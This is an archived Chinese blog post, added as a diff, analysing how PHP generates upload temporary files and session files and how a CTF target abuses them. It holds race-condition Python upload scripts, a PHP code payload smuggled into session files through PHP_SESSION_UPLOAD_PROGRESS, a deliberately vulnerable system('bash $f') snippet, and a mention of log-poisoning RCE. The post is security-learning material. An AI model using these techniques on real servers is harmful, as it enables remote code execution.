@@ -1,0 +1,275 @@
+---
+title: PHP临时文件生成分析及利用
+author: the0n3
+blog_name: the0n3
+blog_url: https://the0n3.top/
+source_url: https://the0n3.top/posts/php-tmp-file
+published_at: '2027-01-01'
+archived_at: '2027-01-01'
+category: 01-web-security
+tags: []
+summary: 昨天在测试沫沫的靶机Phptmp时，一个无字母数字RCE漏洞的web入口，第一版很容易的通过取反的方案实现了rce打穿了，给作者反馈后，第二版上ban掉了异或取反等无字母数字的利用方案，引导选手往作者预期的“临时文件”利用方向去做。测试完后，有些意犹未尽，水篇文章来分析一下PHP临时文件的生成机制和利用方式。
+  PHP场...
+license: 版权归原作者所有
+content_hash: sha256:906c5f8b244f06f14d5d04b3bfaec7d20940b3e9b7332ceef5b68098cd121cab
+---
+
+> **原文标题**：PHP临时文件生成分析及利用
+> **作者 / 博客**：the0n3（[the0n3](https://the0n3.top/)）
+> **原文链接**：<https://the0n3.top/posts/php-tmp-file>
+> **发布日期**：2027-01-01 ｜ **归档日期**：2027-01-01
+> **版权声明**：本文归档仅用于网络安全技术学习与防原链接失效备份，版权归原作者所有。如原作者不希望被收录，请提交 Issue，我们将第一时间移除。
+
+---
+
+发布于: 2026-10-08 10:08
+· 更新于: 2026-11-19 14:07
+
+昨天在测试沫沫的靶机Phptmp时，一个无字母数字RCE漏洞的web入口，第一版很容易的通过取反的方案实现了rce打穿了，给作者反馈后，第二版上ban掉了异或取反等无字母数字的利用方案，引导选手往作者预期的“临时文件”利用方向去做。测试完后，有些意犹未尽，水篇文章来分析一下PHP临时文件的生成机制和利用方式。
+
+PHP场景下常利用的临时文件包括：文件上传生成的临时文件、PHP的登录或上传留下的session临时文件。
+
+## 文件上传生成临时文件
+
+临时文件的产生原因：PHP 在接收任何 multipart/form-data 请求时，会在脚本执行前由 SAPI 层自动解析请求体，把文件部分写入临时目录upload_tmp_dir（默认 /tmp），并填充好 $_FILES 和 $_POST。这个过程与脚本是否真的处理上传无关——只要请求格式是 multipart，PHP 就会先落盘再交控制权，Web 服务器（Apache/Nginx）只负责转发原始请求体。因此，即使你直接伪造一个 multipart 请求、脚本里完全没有上传逻辑，PHP 依然会在 /tmp 留下临时文件，注意这个临时文件只能短暂存在。
+
+临时文件存放位置：在 php.ini 中配置 upload_tmp_dir 为空，PHP 会默认把临时文件存放在 /tmp 目录。可能受 systemd 的 PrivateTmp隔离机制，systemd 可以为每个服务进程挂载一个独立的、私有的 /tmp（如 apache 的 /tmp 物理路径为/tmp/systemd-private-*-apache2.service-*/tmp），普通用户shell进程在全局命名空间，服务用户进程在私有命名空间，表现为普通用户demo与apache服务运行用户www-data看到/tmp不同的情况。
+
+![php upload_tmp_dir配置为空](./images/01.webp)
+
+![systemd PrivateTmp隔离机制](./images/02.webp)
+
+为什么存放在 /tmp 目录，不是存在内存里？如果把临时文件都存放在内存里，用户并发上传大文件，可能会耗尽内存。
+
+临时文件的存活窗口等于 PHP 请求的生命周期：从 SAPI 解析完 multipart、把文件写入 /tmp 开始，到脚本执行完毕、request shutdown 清理为止。窗口由实际处理该请求的脚本决定，与上传目标页面绑定。如果目标脚本里有 sleep(1) 这类耗时操作，窗口就会被拉长到约 1 秒以上，为竞争条件利用创造时间差。Amazing，有新思路了。
+
+演示一个简单的PHP服务端：
+
+```php
+<?php
+# c.php
+echo 111;
+sleep(3);
+```
+
+伪造文件上传脚本：
+
+```python
+import io
+import requests
+import threading
+import time
+
+url = 'http://192.168.56.154/c.php'
+
+def write():
+    while True:
+        fileBytes = io.BytesIO(b'222')
+        try:
+            requests.post(url,files={'file': ('1.jpg', fileBytes, 'image/jpeg')},timeout=5,)
+        except Exception:
+            pass
+if __name__ == '__main__':
+    for _ in range(30):
+        threading.Thread(target=write, daemon=True).start()
+
+    while True:
+        time.sleep(0.05)
+```
+
+实验成功展示，随着python脚本不断伪造文件上传请求，服务端/tmp目录下产生很多php的临时文件，使用随机文件名临时存放了我们上传的文件，在上传脚本停下后，临时文件短暂存在并消失。
+
+![python脚本伪造文件上传](./images/03.webp)
+
+这个临时文件名生成算法很有意思，重点介绍下。我所了解到的生成算法有两种，这里先讲**新版的生成算法**。靶机使用了PHP 8.4.24，下面以8.4.24为例。临时文件生成逻辑源码：<https://github.com/php/php-src/blob/php-8.4.24/main/php_open_temporary_file.c>
+
+临时文件名由前缀（pfx）+ 随机后缀组成，核心目标是让文件名不可预测且足够随机，避免被恶意猜测或碰撞。
+
+在其他场景函数内部调用创建临时文件函数时，临时文件名生成算法流程：
+
+- 确定前缀。传入前缀参数`pfx`，若为 NULL，会默认设"tmp."。
+- 生成 64 位随机数。
+- 用 base32 编码随机数。使用自定义的base32编码表`0123456789abcdefghijklmnopqrstuv`，把 64 位随机数编码为 13 个字符（log(2⁶⁴)/log(32) ≈ 12.8，向上取 13）。
+- 从随机数中获取13位随机数。循环 13 次，每次用 random % 32 从字母表取一个字符写入，然后 random /= 32 右移一位（等价于整除 32），直到写满 13 个字符。
+- 解析目录为绝对路径。取当前工作目录，把传入目录解析成规范化绝对路径。
+- 拼接 mkstemp 模板。Unix 下拼成 <目录>/<随机前缀>XXXXXX，XXXXXX 是 mkstemp 要求的 6 位占位符。Windows这里暂不讨论，感兴趣自行阅读分析。
+- 替换 mkstemp 模板。调用系统提供的 mkstemp 函数，把模板末尾 6 个 X 原地替换为随机字符，并创建文件。无 mkstemp 的系统退化为 mktemp 生成名再 open。
+
+可以定位到这次讨论的/tmp目录下文件上传生成的临时文件逻辑[文件上传创建临时文件](https://github.com/php/php-src/blob/php-8.4.24/main/rfc1867.c#L1006)
+
+![调用创建临时文件函数](./images/04.webp)
+
+![文件上传调用创建临时文件函数时传入php前缀](./images/05.webp)
+
+**旧版临时文件生成算法**，以PHP 5.4.34为例，生成逻辑简单很多。<https://github.com/php/php-src/blob/php-5.4.34/main/php_open_temporary_file.c#L97>
+
+构造文件名模板spprintf(&opened_path, 0, "%s%s%sXXXXXX", new_state.cwd, trailing_slash, pfx)，生成的文件名格式是<目录>/<前缀>XXXXXX，pfx同样如果为空设置为`tmp.`，末尾拼接6位XXXXXX占位符，再使用mkstemp()生成随机字符并提供模板的占位符，以 0600 权限创建并打开文件。如果mkstemp不存在，使用mktemp()生成随机字符并替换模板的占位符。这里讲的是Linux下的生成算法，Windows下有所不同，这里不做讨论。
+
+## session会话文件
+
+Session 文件（会话文件）是指在计算机、Web 开发或特定软件中，用来记录用户在某次“会话（Session）”期间的状态、变量或操作信息的文件。在Web开发中，HTTP 协议本身是“无状态”的（即服务器不会记住你上一次发了什么请求）。Web 服务器（如 PHP）会将用户的登录状态、购物车数据、临时变量等保存在服务器端的 Session 文件中，服务端返回响应给客户端设置一个 Session ID（通常通过 Cookie 传递），客户端在后续请求中携带这个 Session ID，服务器就能识别用户的身份并恢复之前的状态。
+
+Session会话文件在服务端的保存路径一般是由 PHP 的 session.save_path 配置项决定的，如果为空，则默认使用系统的临时目录/tmp。每个 Session 文件的命名通常是 sess_加上一个唯一的 Session ID，例如 sess_abc123xyz。
+
+该靶机默认配置的Session保存路径为：/var/lib/php/sessions/，1440秒后过期，但不会被GC删除，在debian下通过定时任务每30分钟自动删除。
+
+![session默认配置](./images/06.webp)
+
+PHP常见的临时文件保存目录：
+
+```
+/tmp/
+/tmp/sessions/
+/var/lib/php/
+/var/lib/php/sessions/
+```
+
+举个例子：
+
+```php
+<?php
+session_start();
+
+if (isset($_GET['u'])) {
+    $_SESSION['user'] = $_GET['u'];
+} elseif (!isset($_SESSION['user'])) {
+    $_SESSION['user'] = 'guest';
+}
+
+echo "Hi, " . $_SESSION['user'];
+```
+
+使用第二次返回的cookie访问，在第三次没有带u参数访问时，仍然可以得到第二次身份验证的结果。
+
+![session状态验证](./images/07.webp)
+
+![session数据查看](./images/08.webp)
+
+上面演示里通过$_SESSION变量来控制session文件里每个变量的值，要求服务端脚本提供对应的功能，还是太吃操作了，那么有没有更~~猖獗~~友好一点的利用手法？有的兄弟。
+
+Session Upload Progress 最初是PHP为上传进度条设计的一个功能，在上传文件较大的情况下，PHP将进行流式上传，并将进度信息放在Session中，此时即使用户没有初始化Session，PHP也会自动初始化Session。
+
+PHP配置文件里默认开启了通过 session 状态文件记录文件上传进度的功能和自动清理 session 文件中的上传进度记录内容的功能，并且这个记录文件上传的 sessionid 和 PHP_SESSION_UPLOAD_PROGRESS 是我们可控的，sessionid可以让我们控制文件名，PHP_SESSION_UPLOAD_PROGRESS 这个变量的值可以让我们控制部分文件内容（上传进度）。自动清理功能会在上传完成后清理掉 session 文件中的上传进度记录内容，不会删除整个 session 文件。
+
+![PHP上传进度记录配置默认值](./images/09.webp)
+
+演示一个简单的PHP服务端：
+
+```php
+<?php
+echo 111;
+sleep(3);
+```
+
+python伪造文件上传请求的测试脚本：
+
+```python
+import io
+import requests
+import threading
+import time
+
+url = 'http://192.168.56.154/c.php'
+
+def write():
+    while True:
+        # 构造大文件内容，让上传持续一段时间
+        fileBytes = io.BytesIO(b'A' * (5 * 1024 * 1024))  # 5MB
+        files = {
+            'file': ('1.jpg', fileBytes, 'image/jpeg'),
+        }
+        data = {
+            # 这个字段名必须等于 session.upload_progress.name
+            'PHP_SESSION_UPLOAD_PROGRESS': '<?php phpinfo();?>',
+        }
+        cookies = {
+            # 控制sessionid，从而控制文件名
+            'PHPSESSID': 'test123',
+        }
+        try:
+            requests.post(url, files=files, data=data, cookies=cookies, timeout=10)
+        except Exception:
+            pass
+
+if __name__ == '__main__':
+    for _ in range(10):
+        threading.Thread(target=write, daemon=True).start()
+    while True:
+        time.sleep(0.05)
+```
+
+条件竞争拿到一个成功案例，文件内容如下：
+
+```
+upload_progress_<?php phpinfo();?>|a:5:{s:10:"start_time";i:1791449342;s:14:"content_length";i:5243173;s:15:"bytes_proce
+ssed";i:5244;s:4:"done";b:0;s:5:"files";a:1:{i:0;a:7:{s:10:"field_name";s:4:"file";s:4:"name";s:5:"1.jpg";s:8:"tmp_name"
+;N;s:5:"error";i:0;s:4:"done";b:0;s:10:"start_time";i:1791449342;s:15:"bytes_processed";i:5244;}}}
+```
+
+![PHP条件竞争获取文件上传进度文件](./images/10.webp)
+
+session 文件是"存储层"，progress.php 是"读取层"，前端 JS 是"展示层"。这个设计预期流程如下：
+
+```
+浏览器上传文件
+    ↓
+PHP 在解析 multipart 过程中，不断更新 $_SESSION['upload_progress_<key>']
+    ↓
+$_SESSION 被序列化写入 /var/lib/php/sessions/sess_<id>
+    ↓
+前端 JS 轮询 progress.php
+    ↓
+progress.php 读 $_SESSION，取出 bytes_processed / content_length，JSON 返回
+    ↓
+前端计算百分比，更新进度条
+```
+
+可以通过合理设置 PHP_SESSION_UPLOAD_PROGRESS 的值，来控制 session 文件的内容。
+
+```python
+def write():
+    while True:
+        # 构造大文件内容，让上传持续一段时间
+        fileBytes = io.BytesIO(b'A' * (5 * 1024 * 1024))  # 5MB
+        files = {
+            'file': ('1.jpg', fileBytes, 'image/jpeg'),
+        }
+        data = {
+            # 这个字段名必须等于 session.upload_progress.name
+            'PHP_SESSION_UPLOAD_PROGRESS': '''
+<?php phpinfo();?>
+111
+222
+333
+''',
+```
+
+![控制session文件内容](./images/11.webp)
+
+## 简单测试
+
+给出一道简单的PHP题目
+
+```php
+<?php
+highlight_file(__FILE__);
+
+$f = $_GET['f'] ?? '';
+if (file_exists($f)) {
+    system("bash $f");
+}
+```
+
+经倒春寒测试，利用nginx日志文件访客UA自定义为shell命令完成了RCE。
+
+## 优缺点总结
+
+了解以上两种场景的临时文件利用方式后，可以总结出一些出优缺点了。
+
+文件上传生成临时文件的场景下，临时文件名长度固定为9位或22位，文件名不可控、不可预测，内容完全可控。
+session临时文件场景下，临时文件名可控，会拼接固定前缀sess_，内容不完全可控。
+
+标签:
+[#php](/tags/php/)
+
+推荐阅读
